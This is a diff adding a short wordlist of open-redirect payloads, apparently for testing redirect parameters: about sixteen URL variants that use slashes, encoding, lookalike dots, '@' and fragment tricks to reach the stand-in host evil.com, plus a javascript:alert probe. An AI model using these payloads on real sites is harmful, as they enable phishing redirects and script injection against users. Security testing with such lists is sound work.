@@ -1,0 +1,19 @@
+# Open Redirect Payloads
+# Test redirect parameters for unvalidated redirects.
+
+//evil.com
+///evil.com
+////evil.com
+https://evil.com
+//evil.com/%2F..
+//evil.com/%2F%2F..
+https:evil.com
+//evil%2ecom
+//evil。com
+%2F%2Fevil.com
+\/\/evil.com
+/\evil.com
+https://legitimate.com.evil.com
+https://legitimate.com@evil.com
+https://evil.com#https://legitimate.com
+javascript:alert(document.domain)
